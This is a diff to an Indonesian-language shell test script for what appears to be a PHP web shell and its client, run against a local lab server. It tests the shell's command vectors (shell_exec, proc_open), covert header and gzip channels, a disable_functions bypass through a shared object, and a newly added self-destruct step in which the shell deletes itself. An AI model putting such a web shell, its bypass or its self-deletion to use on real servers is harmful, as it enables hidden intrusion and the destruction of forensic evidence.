@@ -77,6 +77,10 @@ echo "$PROBE" | head -c 600; echo
 echo "$PROBE" | grep -q 'shell_exec' && pass "probe melaporkan vektor" || fail "probe kosong"
 echo "$PROBE" | grep -q 'proc_open' && echo "$PROBE" | python3 -c 'import json,sys;d=json.load(sys.stdin);sys.exit(0 if d["vectors"]["proc_open"] is False else 1)' && pass "proc_open terdeteksi mati" || fail "proc_open tidak terdeteksi mati"
 
+say "2b. kanal alternatif: header dan gzip"
+$CLIENT -u "$URL" --header probe | grep -q '"php"' && pass "kanal header X-P/X-Q" || fail "kanal header"
+$CLIENT -u "$URL" --gzip probe | grep -q '"php"' && pass "respons gzip" || fail "respons gzip"
+
 say "3. exec vs jalur file"
 OUT=$($CLIENT -u "$URL" exec "id"); echo "exec id -> $OUT"
 [ "$OUT" = "[no-exec]" ] && pass "exec diblokir (sesuai profil)" || fail "exec tidak diblokir: $OUT"
@@ -97,6 +101,12 @@ start_server lab/paranoid.ini
 OUT=$($CLIENT -u "$URL" bypass "id > $ROOT/tmp/bypass2.txt" --data bypass.so)
 rm -f "$ROOT/tmp/bypass2.txt"; sleep 0.5
 [ "$OUT" = "[no-bypass]" ] && pass "bypass berhenti bersih: $OUT" || fail "bypass masih jalan: $OUT"
+
+say "6. self-destruct"
+cp decept.php "$WEB/dead.php"
+$CLIENT -u "http://127.0.0.1:$PORT/dead.php" destroy >/dev/null
+sleep 0.5
+[ ! -f "$WEB/dead.php" ] && pass "shell menghapus dirinya sendiri" || fail "self-destruct gagal"
 
 echo
 if [ "$FAIL" -eq 0 ]; then echo "SEMUA LANGKAH LULUS"; else echo "$FAIL langkah gagal"; fi
